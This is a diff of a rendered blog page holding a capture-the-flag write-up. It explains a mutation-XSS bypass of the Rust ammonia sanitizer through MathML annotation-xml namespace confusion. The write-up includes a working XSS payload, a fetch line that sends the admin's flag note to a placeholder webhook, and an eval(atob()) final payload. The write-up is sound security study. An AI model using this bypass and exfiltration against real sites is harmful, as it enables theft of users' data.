@@ -31,7 +31,7 @@
 
 
 
-<script defer language="javascript" type="text/javascript" src="/js/bundle.min.5991d603939a6d188be342b278a4555db90f163903158c623d2c39fde3d82cb3.js"></script>
+<script defer language="javascript" type="text/javascript" src="/js/bundle.min.d451ff92e80abc2a828eb9bb262e4db374bd4e954642f9245c54eec84bf690f3.js"></script>
 
 
 
@@ -118,13 +118,13 @@
 
 
 
-<meta name="generator" content="Hugo 0.147.3">
+<meta name="generator" content="Hugo 0.172.1">
 
 
     
     
 
-<link type="text/css" rel="stylesheet" href="/css/bundle.min.b5eaddd9a28696cdc8c031f4520174a4bdea465f9e0b47bb0ec6846a5bd100fc.css">
+<link type="text/css" rel="stylesheet" href="/css/bundle.min.cb07e71d6df1e9ac23937466ae0d1f2c24a179fffc3c35bd5f71c845e1968ac7.css">
 
 
     
@@ -491,7 +491,7 @@ link: <a href="https://awesomenotes2.online/" target="_blank">https://awesomenot
 <code>/api/note/:note - view note</code>
 <em>note - admins note is in /api/note/flag</em></p>
 <p>The following function handles the creation of notes:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-rs" data-lang="rs"><span style="display:flex;"><span><span style="color:#66d9ef">async</span> <span style="color:#66d9ef">fn</span> <span style="color:#a6e22e">upload_note</span>(
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-rs" data-lang="rs"><span style="display:flex;"><span><span style="color:#66d9ef">async</span> <span style="color:#66d9ef">fn</span> <span style="color:#a6e22e">upload_note</span>(
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">mut</span> multipart: <span style="color:#a6e22e">Multipart</span>,
 </span></span><span style="display:flex;"><span>) -&gt; (StatusCode, Result<span style="color:#f92672">&lt;</span>HeaderMap<span style="color:#f92672">&lt;</span>HeaderValue<span style="color:#f92672">&gt;</span>, <span style="color:#f92672">&amp;</span>&#39;static <span style="color:#66d9ef">str</span><span style="color:#f92672">&gt;</span>) {
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">let</span> <span style="color:#66d9ef">mut</span> body: Option<span style="color:#f92672">&lt;</span>String<span style="color:#f92672">&gt;</span> <span style="color:#f92672">=</span> None;
@@ -520,7 +520,7 @@ link: <a href="https://awesomenotes2.online/" target="_blank">https://awesomenot
 </span></span></span><span style="display:flex;"><span><span style="color:#75715e">            Thank god we don&#39;t have any more XSS vulnerabilities now 🙏
 </span></span></span><span style="display:flex;"><span><span style="color:#75715e">        */</span>
 </span></span><span style="display:flex;"><span>        <span style="color:#75715e">// .add_generic_attribute_prefixes(&amp;[&#34;hx-&#34;])
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>        .clean(<span style="color:#f92672">&amp;</span>body)
+</span></span></span><span style="display:flex;"><span>        .clean(<span style="color:#f92672">&amp;</span>body)
 </span></span><span style="display:flex;"><span>        .to_string();
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">let</span> <span style="color:#66d9ef">mut</span> name <span style="color:#f92672">=</span> [<span style="color:#ae81ff">0</span><span style="color:#66d9ef">u8</span>; <span style="color:#ae81ff">32</span>];
 </span></span><span style="display:flex;"><span>    fs::File::open(<span style="color:#e6db74">&#34;/dev/urandom&#34;</span>)
@@ -539,13 +539,14 @@ link: <a href="https://awesomenotes2.online/" target="_blank">https://awesomenot
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>Whatever html content we provide is passed through the <a href="https://docs.rs/ammonia/latest/ammonia/" target="_blank">ammonia library</a>, which is</p>
 <blockquote>
-<p>a whitelist-based HTML sanitization library, designed to prevent cross-site scripting, layout breaking, and clickjacking caused by untrusted user-provided HTML being mixed into a larger web page.</p></blockquote>
+<p>a whitelist-based HTML sanitization library, designed to prevent cross-site scripting, layout breaking, and clickjacking caused by untrusted user-provided HTML being mixed into a larger web page.</p>
+</blockquote>
 <p>Along with the default allowed tags and attributes of ammonia, a custom list of <code>TAGS</code> which are math tags, and the style tag is also allowed using <code>.add_tags</code>.</p>
 <p>These extra tags being allowed hint at Mutation XSS which can be achieved by using namespace confusion involving the <code>mathml</code> and <code>html</code> namespace.</p>
 <h2 id="exploitation">Exploitation</h2>
 <p>Initially, we created a testing setup locally just to inspect how different tags interact with each other when the <code>clean</code> function of ammonia is run against it.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-rs" data-lang="rs"><span style="display:flex;"><span><span style="color:#75715e">// list of TAGS
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span><span style="color:#66d9ef">fn</span> <span style="color:#a6e22e">main</span>() {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-rs" data-lang="rs"><span style="display:flex;"><span><span style="color:#75715e">// list of TAGS
+</span></span></span><span style="display:flex;"><span><span style="color:#66d9ef">fn</span> <span style="color:#a6e22e">main</span>() {
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">let</span> init<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;&lt;script&gt;alert(1)&lt;/script&gt;&#34;</span>;
 </span></span><span style="display:flex;"><span>
@@ -571,11 +572,11 @@ link: <a href="https://awesomenotes2.online/" target="_blank">https://awesomenot
 </ul>
 <p>The above payload does not work for us as the <code>&lt;mglyph&gt;</code> tag is not present in the allowlist.</p>
 <p>With the above concepts in mind, we can take a quick look at the part of the source code of ammonia that deals with checking namespaces of parent and child elements - <a href="https://github.com/rust-ammonia/ammonia/blob/master/src/lib.rs#L2023" target="_blank">check expected namespace function</a></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-rs" data-lang="rs"><span style="display:flex;"><span><span style="color:#f92672">..</span>.
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-rs" data-lang="rs"><span style="display:flex;"><span><span style="color:#f92672">..</span>.
 </span></span><span style="display:flex;"><span> <span style="color:#75715e">// The only way to switch from mathml to svg/html is with a text integration point
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>        } <span style="color:#66d9ef">else</span> <span style="color:#66d9ef">if</span> parent.ns <span style="color:#f92672">==</span> <span style="color:#a6e22e">ns!</span>(mathml) <span style="color:#f92672">&amp;&amp;</span> child.ns <span style="color:#f92672">!=</span> <span style="color:#a6e22e">ns!</span>(mathml) {
+</span></span></span><span style="display:flex;"><span>        } <span style="color:#66d9ef">else</span> <span style="color:#66d9ef">if</span> parent.ns <span style="color:#f92672">==</span> <span style="color:#a6e22e">ns!</span>(mathml) <span style="color:#f92672">&amp;&amp;</span> child.ns <span style="color:#f92672">!=</span> <span style="color:#a6e22e">ns!</span>(mathml) {
 </span></span><span style="display:flex;"><span>            <span style="color:#75715e">// https://html.spec.whatwg.org/#mathml
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>            <span style="color:#a6e22e">matches!</span>(
+</span></span></span><span style="display:flex;"><span>            <span style="color:#a6e22e">matches!</span>(
 </span></span><span style="display:flex;"><span>                <span style="color:#f92672">&amp;*</span>parent.local,
 </span></span><span style="display:flex;"><span>                <span style="color:#e6db74">&#34;mi&#34;</span> <span style="color:#f92672">|</span> <span style="color:#e6db74">&#34;mo&#34;</span> <span style="color:#f92672">|</span> <span style="color:#e6db74">&#34;mn&#34;</span> <span style="color:#f92672">|</span> <span style="color:#e6db74">&#34;ms&#34;</span> <span style="color:#f92672">|</span> <span style="color:#e6db74">&#34;mtext&#34;</span> <span style="color:#f92672">|</span> <span style="color:#e6db74">&#34;annotation-xml&#34;</span>
 </span></span><span style="display:flex;"><span>            )
@@ -587,12 +588,14 @@ link: <a href="https://awesomenotes2.online/" target="_blank">https://awesomenot
 math annotation-xml if it has an attribute called encoding whose value is equal to either text/html or application/xhtml+xml
 svg foreignObject
 svg desc
-svg title</p></blockquote>
+svg title</p>
+</blockquote>
 <p>This mentions an attribute <code>encoding</code> which can have different values producing different functionality in how contents within it are parsed.
 Quoting from <a href="https://w3c.github.io/mathml/spec.html#mixing_elements_annotation_xml" target="_blank">https://w3c.github.io/mathml/spec.html#mixing_elements_annotation_xml</a>:</p>
 <blockquote>
 <p>If the annotation-xml has an encoding attribute that is (ignoring case differences) text/html or annotation/xhtml+xml then the content is parsed as HTML and placed (initially) in the HTML namespace.
-Otherwise, it is parsed as foreign content and parsed in a more XML-like manner (like MathML itself in HTML) in which /&gt; signifies an empty element. Content will be placed in the MathML namespace.</p></blockquote>
+Otherwise, it is parsed as foreign content and parsed in a more XML-like manner (like MathML itself in HTML) in which /&gt; signifies an empty element. Content will be placed in the MathML namespace.</p>
+</blockquote>
 <p>This basically translates to:</p>
 <ul>
 <li>If there is <code>encoding=&quot;text/html&quot;</code>, content will be placed in the <code>html</code> namespace.</li>
@@ -602,16 +605,16 @@ Otherwise, it is parsed as foreign content and parsed in a more XML-like manner 
 <h2 id="mxss-explanation">mXSS Explanation</h2>
 <p><code>&lt;math&gt;&lt;annotation-xml encoding=&quot;text/html&quot;&gt;&lt;style&gt;&lt;img src=x onerror=&quot;alert(1)&quot;&gt;&lt;/style&gt;&lt;/annotation-xml&gt;&lt;/math&gt;</code></p>
 <p>The above payload can be used to pop an alert on the page. To understand why this works, we can first look at the html that ammonia returns when the payload is parsed.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>Input - &lt;<span style="color:#f92672">math</span>&gt;&lt;<span style="color:#f92672">annotation-xml</span> <span style="color:#a6e22e">encoding</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;text/html&#34;</span>&gt;&lt;<span style="color:#f92672">style</span>&gt;<span style="color:#f92672">&lt;</span><span style="color:#f92672">img</span> <span style="color:#f92672">src</span><span style="color:#f92672">=</span><span style="color:#f92672">x</span> <span style="color:#f92672">onerror</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;alert(1)&#34;</span><span style="color:#f92672">&gt;</span>&lt;/<span style="color:#f92672">style</span>&gt;&lt;/<span style="color:#f92672">annotation-xml</span>&gt;&lt;/<span style="color:#f92672">math</span>&gt;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>Input - &lt;<span style="color:#f92672">math</span>&gt;&lt;<span style="color:#f92672">annotation-xml</span> <span style="color:#a6e22e">encoding</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;text/html&#34;</span>&gt;&lt;<span style="color:#f92672">style</span>&gt;<span style="color:#f92672">&lt;</span><span style="color:#f92672">img</span> <span style="color:#f92672">src</span><span style="color:#f92672">=</span><span style="color:#f92672">x</span> <span style="color:#f92672">onerror</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;alert(1)&#34;</span><span style="color:#f92672">&gt;</span>&lt;/<span style="color:#f92672">style</span>&gt;&lt;/<span style="color:#f92672">annotation-xml</span>&gt;&lt;/<span style="color:#f92672">math</span>&gt;
 </span></span><span style="display:flex;"><span>Output - &lt;<span style="color:#f92672">math</span>&gt;&lt;<span style="color:#f92672">annotation-xml</span>&gt;&lt;<span style="color:#f92672">style</span>&gt;<span style="color:#f92672">&lt;</span><span style="color:#f92672">img</span> <span style="color:#f92672">src</span><span style="color:#f92672">=</span><span style="color:#f92672">x</span> <span style="color:#f92672">onerror</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;alert(1)&#34;</span><span style="color:#f92672">&gt;</span>&lt;/<span style="color:#f92672">style</span>&gt;&lt;/<span style="color:#f92672">annotation-xml</span>&gt;&lt;/<span style="color:#f92672">math</span>&gt;
 </span></span></code></pre></div><p><code>encoding=&quot;text/html&quot;</code> treats the <code>style</code> tag in the html namespace and hence, content inside it is treated as plaintext and no filtering is done on it but when the attribute is removed, <code>style</code> tag is now in the <code>mathml</code> namespace where tags within the <code>style</code> tag are considered as html tags.</p>
 <p>Trying out the output in a live-dom viewer such as <a href="https://software.hixie.ch/utilities/js/live-dom-viewer/" target="_blank">https://software.hixie.ch/utilities/js/live-dom-viewer/</a> shows the difference between how the DOM views the input and the output.</p>
 <h3 id="final-steps">Final steps</h3>
 <p>Now that we have XSS, we just have to make the admin visit the <code>/api/note/flag</code> endpoint and send the content to a domain controlled by us.
 For that we can use</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#a6e22e">fetch</span>(<span style="color:#e6db74">`/api/note/flag`</span>).<span style="color:#a6e22e">then</span>((<span style="color:#a6e22e">r</span>)=&gt;<span style="color:#a6e22e">r</span>.<span style="color:#a6e22e">text</span>()).<span style="color:#a6e22e">then</span>((<span style="color:#a6e22e">r</span>)=&gt;<span style="color:#a6e22e">location</span><span style="color:#f92672">=</span><span style="color:#e6db74">`&lt;webhook&gt;?a=`</span><span style="color:#f92672">+</span>encodeURIComponent(<span style="color:#a6e22e">r</span>))
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#a6e22e">fetch</span>(<span style="color:#e6db74">`/api/note/flag`</span>).<span style="color:#a6e22e">then</span>((<span style="color:#a6e22e">r</span>)=&gt;<span style="color:#a6e22e">r</span>.<span style="color:#a6e22e">text</span>()).<span style="color:#a6e22e">then</span>((<span style="color:#a6e22e">r</span>)=&gt;<span style="color:#a6e22e">location</span><span style="color:#f92672">=</span><span style="color:#e6db74">`&lt;webhook&gt;?a=`</span><span style="color:#f92672">+</span>encodeURIComponent(<span style="color:#a6e22e">r</span>))
 </span></span></code></pre></div><p>Final payload:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">math</span>&gt;&lt;<span style="color:#f92672">annotation-xml</span> <span style="color:#a6e22e">encoding</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;text/html&#34;</span>&gt;&lt;<span style="color:#f92672">style</span>&gt;<span style="color:#f92672">&lt;</span><span style="color:#f92672">img</span> <span style="color:#f92672">src</span><span style="color:#f92672">=</span><span style="color:#f92672">x</span> <span style="color:#f92672">onerror</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;eval(atob(`&lt;base64 payload`))&#34;</span><span style="color:#f92672">&gt;</span>&lt;/<span style="color:#f92672">style</span>&gt;&lt;/<span style="color:#f92672">annotation-xml</span>&gt;&lt;/<span style="color:#f92672">math</span>&gt;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">math</span>&gt;&lt;<span style="color:#f92672">annotation-xml</span> <span style="color:#a6e22e">encoding</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;text/html&#34;</span>&gt;&lt;<span style="color:#f92672">style</span>&gt;<span style="color:#f92672">&lt;</span><span style="color:#f92672">img</span> <span style="color:#f92672">src</span><span style="color:#f92672">=</span><span style="color:#f92672">x</span> <span style="color:#f92672">onerror</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;eval(atob(`&lt;base64 payload`))&#34;</span><span style="color:#f92672">&gt;</span>&lt;/<span style="color:#f92672">style</span>&gt;&lt;/<span style="color:#f92672">annotation-xml</span>&gt;&lt;/<span style="color:#f92672">math</span>&gt;
 </span></span></code></pre></div>
   
   
